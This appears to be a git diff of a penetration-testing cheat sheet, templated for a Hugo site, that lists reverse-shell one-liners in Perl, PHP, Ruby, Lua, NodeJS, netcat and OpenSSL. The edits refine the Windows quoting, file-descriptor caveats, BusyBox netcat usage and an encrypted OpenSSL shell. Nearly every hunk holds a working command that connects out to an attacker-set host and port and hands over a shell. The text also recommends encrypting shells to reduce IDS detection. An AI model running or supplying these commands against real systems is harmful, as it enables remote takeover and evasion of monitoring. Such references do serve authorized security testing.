@@ -93,7 +93,7 @@ perl -e 'use Socket;$i="{{< param "war.lhost" >}}";$p={{< param "war.lport" >}};
 ### PERL Windows
 
 ```sh
-perl -MIO -e '$c=new IO::Socket::INET(PeerAddr,"{{< param "war.lhost" >}}:{{< param "war.lport" >}}");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;'
+perl -MIO -e "$c=new IO::Socket::INET(PeerAddr,'{{< param "war.lhost" >}}:{{< param "war.lport" >}}');STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;"
 ```
 
 ### Python
@@ -111,6 +111,9 @@ C:\Python27\python.exe -c "(lambda __y, __g, __contextlib: [[[[[[[(s.connect(('{
 ```
 
 ### PHP
+
+The first one assumes that the socket gets file descriptor 3.
+If it connects without giving a shell, use the second.
 
 ```sh
 php -r '$sock=fsockopen("{{< param "war.lhost" >}}",{{< param "war.lport" >}});exec("/bin/sh -i <&3 >&3 2>&3");'
@@ -133,7 +136,7 @@ ruby -rsocket -e 's=TCPSocket.open("{{< param "war.lhost" >}}",{{< param "war.lp
 ### Ruby Windows
 
 ```sh
-ruby -rsocket -e 'c=TCPSocket.new("{{< param "war.lhost" >}}","{{< param "war.lport" >}}");while(cmd=c.gets);IO.popen(cmd,"r"){|io|c.print io.read}end'
+ruby -rsocket -e "c=TCPSocket.new('{{< param "war.lhost" >}}','{{< param "war.lport" >}}');while(cmd=c.gets);IO.popen(cmd,'r'){|io|c.print io.read}end"
 ```
 
 ### Golang
@@ -167,7 +170,8 @@ For Linux:
 
 ### Lua
 
-Requires the LuaSocket library.
+Requires the LuaSocket library,
+and assumes that the socket gets file descriptor 3.
 
 ```sh
 lua -e "local s=require('socket');local t=s.tcp();t:connect('{{< param "war.lhost" >}}',{{< param "war.lport" >}});os.execute('/bin/sh -i <&3 >&3 2>&3')"
@@ -176,7 +180,7 @@ lua -e "local s=require('socket');local t=s.tcp();t:connect('{{< param "war.lhos
 ### Lua Windows
 
 ```sh
-lua5.1 -e 'local host, port = "{{< param "war.lhost" >}}", {{< param "war.lport" >}} local socket = require("socket") local tcp = socket.tcp() local io = require("io") tcp:connect(host, port); while true do local cmd, status, partial = tcp:receive() local f = io.popen(cmd, "r") local s = f:read("*a") f:close() tcp:send(s) if status == "closed" then break end end tcp:close()'
+lua5.1 -e "local host, port = '{{< param "war.lhost" >}}', {{< param "war.lport" >}} local socket = require('socket') local tcp = socket.tcp() local io = require('io') tcp:connect(host, port); while true do local cmd, status, partial = tcp:receive() local f = io.popen(cmd, 'r') local s = f:read('*a') f:close() tcp:send(s) if status == 'closed' then break end end tcp:close()"
 ```
 
 ### NodeJS
@@ -192,7 +196,7 @@ lua5.1 -e 'local host, port = "{{< param "war.lhost" >}}", {{< param "war.lport"
         sh.stdout.pipe(client);
         sh.stderr.pipe(client);
     });
-    return /a/; // Prevents the Node.js application form crashing
+    return /a/;
 })();
 ```
 
@@ -214,6 +218,8 @@ Inside a Pug (Jade) template:
 ```sh
 nc -e /bin/sh {{< param "war.lhost" >}} {{< param "war.lport" >}}
 ```
+
+In BusyBox, used in Alpine, `-e` must come last: `nc {{< param "war.lhost" >}} {{< param "war.lport" >}} -e /bin/sh`.
 
 Depending on the Netcat version, the `-e` option may not be available, but you still can execute a command after connection being established by redirecting file descriptors.
 A FIFO or named pipe can be created locally so when a connection is established, `/bin/sh` gets executed and the shell prompt is given to the remote machine.[^nc-openbsd]
@@ -243,7 +249,7 @@ A FIFO can be created both with `mknod <path> p` or `mkfifo <path>` .
 
 During an engagement it is imperative to encrypt the communication between the target and the attacker to protect sensitive data and from further activity analysis.
 
-Although most of the tools listed below do not support certificate pinning, meaning they won't protect you against a MITM attack, they can significantly reduce the risk of sniffing and IDS detection. [^cert-pinning]
+The commands below don't verify the certificate of the listener, so they won't protect you against a MITM attack, but they can significantly reduce the risk of sniffing and IDS detection. [^cert-pinning]
 
 ### OpenSSL [^openssl]
 
@@ -259,16 +265,17 @@ openssl req -x509 -newkey rsa:4096 -keyout key.pem -out cert.pem -days 365 -node
 - `-keyout <file>`: send key to `<file>`.
 - `-out`: output file.
 - `-days <int>`: number of days cert is valid for.
-- `-nodes`: don't encrypt the output key.
+- `-nodes`: don't encrypt the output key. Called `-noenc` since OpenSSL 3.0.
 {{</details>}}
 
 #### Listener
 
 ```sh
-openssl s_server -key key.pem -cert cert.pem -port {{< param "war.lport" >}}
+openssl s_server -quiet -key key.pem -cert cert.pem -port {{< param "war.lport" >}}
 ```
 {{<details "Parameters">}}
 - `s_server`: generic SSL/TLS server which listens for connections on a given port using SSL/TLS.
+- `-quiet`: don't print session information or treat some letters, like `Q`, as commands.
 - `-key <key>`: private Key if not in `-cert`; default is `server.pem`.
 - `-cert <cert>`: certificate file to use; default is `server.pem`.
 - `-port <port>`: TCP/IP port to listen on for connections (default: 4433).
@@ -277,11 +284,12 @@ openssl s_server -key key.pem -cert cert.pem -port {{< param "war.lport" >}}
 #### Reverse Shell
 
 ```sh
-mkfifo /tmp/s; /bin/sh -i < /tmp/s 2>&1 | openssl s_client -connect {{< param "war.lhost" >}}:{{< param "war.lport" >}} > /tmp/s 2> /dev/null; rm /tmp/s
+mkfifo /tmp/s; /bin/sh -i < /tmp/s 2>&1 | openssl s_client -quiet -connect {{< param "war.lhost" >}}:{{< param "war.lport" >}} > /tmp/s 2> /dev/null; rm /tmp/s
 ```
 
 {{<details "Parameters">}}
 - `s_client`: generic SSL/TLS client which connects to a remote host using SSL/TLS.
+- `-quiet`: don't print session information or treat some letters, like `Q`, as commands.
 - `-connect`: TCP/IP where to connect (default: 4433).
 {{</details>}}
 
